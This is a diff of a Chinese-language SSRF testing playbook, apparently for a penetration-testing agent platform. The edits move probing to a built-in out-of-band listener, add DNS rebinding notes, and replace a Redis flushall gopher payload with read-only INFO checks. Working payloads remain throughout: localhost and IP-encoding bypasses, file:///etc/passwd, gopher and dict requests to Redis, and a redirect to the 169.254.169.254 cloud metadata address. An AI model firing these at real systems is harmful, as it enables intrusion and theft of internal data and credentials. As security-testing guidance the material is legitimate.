@@ -16,17 +16,15 @@ PDF/截图生成: 传入 URL 生成截图
 
 ## 检测 Payload
 
-### 使用 DNSLog 验证（无回显）
+### 使用平台 OAST（`listener_start` / `oast_token`）验证（无回显）
 
 ```bash
-# 申请一个 dnslog 域名: dnslog.cn / ceye.io / interact.sh
-DNSLOG="your-unique-id.dnslog.cn"
+# 使用 ARTEX 内置带外监听（替代外部公共带外服务，避免沙箱出网限制）
+# 1. 调用 listener_start 启动平台监听，或通过 oast_token 生成带外回调域名 ${OAST_DOMAIN}
+# 2. 发送探测请求
+curl "https://target.com/api/preview?url=http://${OAST_DOMAIN}/ssrf-probe"
 
-# 发送请求
-curl "https://target.com/api/preview?url=http://$DNSLOG/test"
-
-# 去 dnslog 平台查看是否有 DNS 查询记录
-# 有记录 → SSRF 存在
+# 3. 调用 listener_sessions 检查是否收到 DNS/HTTP 回连记录 → 确认 SSRF 存在
 ```
 
 ### 内网探测（确认 SSRF 后）
@@ -106,17 +104,25 @@ http://127.0.0.1/    → http://2130706433/       # 十进制 IP
                      → http://127.1/             # 简写
 
 # 绕过 localhost 过滤
-http://localhost/    → http://[::1]/             # IPv6
-                     → http://127.0.0.1.xip.io/ # DNS 解析到 127
+http://localhost/    → http://[::1]/                   # IPv6
+                     → http://<oast_or_rebind_domain>/ # DNS 解析到 127.0.0.1（见下节 DNS Rebinding）
 
 # 协议变换
 http://internal-host/ → file:///etc/passwd
-                      → gopher://127.0.0.1:6379/_*1...（打 Redis）
+                      → gopher://127.0.0.1:6379/_*1%0d%0a%244%0d%0ainfo%0d%0a（只读 INFO 验证）
                       → dict://127.0.0.1:6379/info
 
 # URL 重定向绕过
-搭建重定向服务: http://attacker.com/redirect → 302 → http://169.254.169.254/
+使用受控回调或平台监听器端点 → 302 → http://169.254.169.254/
 ```
+
+### DNS Rebinding（绕过先校验 IP 后请求的 TOCTOU 过滤）
+
+当目标先对域名做一次 DNS 解析确认非内网 IP，随后再由 HTTP 客户端二次解析发起请求时，详见专题卡片 [dns-rebinding-test.md](dns-rebinding-test.md)：
+
+1. **受控双解析 / TTL=0**：第 1 次解析返回公网哨兵 IP（通过校验），第 2 次解析切换为 `127.0.0.1` 或 `169.254.169.254`；
+2. **随机子域防缓存**：每次探测切换 `<nonce>.rebind.<domain>`，跳过 OS/JVM/连接池 DNS 缓存；
+3. **验证口径**：需看到真实内网响应、云元数据或端口差异报错，而非仅仅收到公网哨兵回连。
 
 ### COS 回源竞态（见了回源再打）
 
@@ -134,13 +140,12 @@ http://internal-host/ → file:///etc/passwd
 
 ## gopher 协议打内网服务
 
-```bash
-# 打 Redis（写 webshell 或计划任务）
-# gopher://127.0.0.1:6379/_RESP编码的命令
-?url=gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A
+> **默认非破坏性原则**：未显式开启 `PostExPosture` / 破坏性验证授权时，Redis/内网服务探测仅使用只读指令（如 `PING`、`INFO`、`CONFIG GET`）证明可达与未授权；仅当 RoE / `PostExPosture` 明确授权深度利用验证时才考虑写测试文件或受控命令执行，禁止执行 `flushall` 等清空生产数据的指令。
 
-# 工具生成 gopher payload
-# gopherus: python gopherus.py --exploit redis
+```bash
+# 只读探活 Redis（PING / INFO）
+# gopher://127.0.0.1:6379/_%2A1%0D%0A%244%0D%0AINFO%0D%0A
+?url=gopher://127.0.0.1:6379/_%2A1%0D%0A%244%0D%0AINFO%0D%0A
 ```
 
 ---
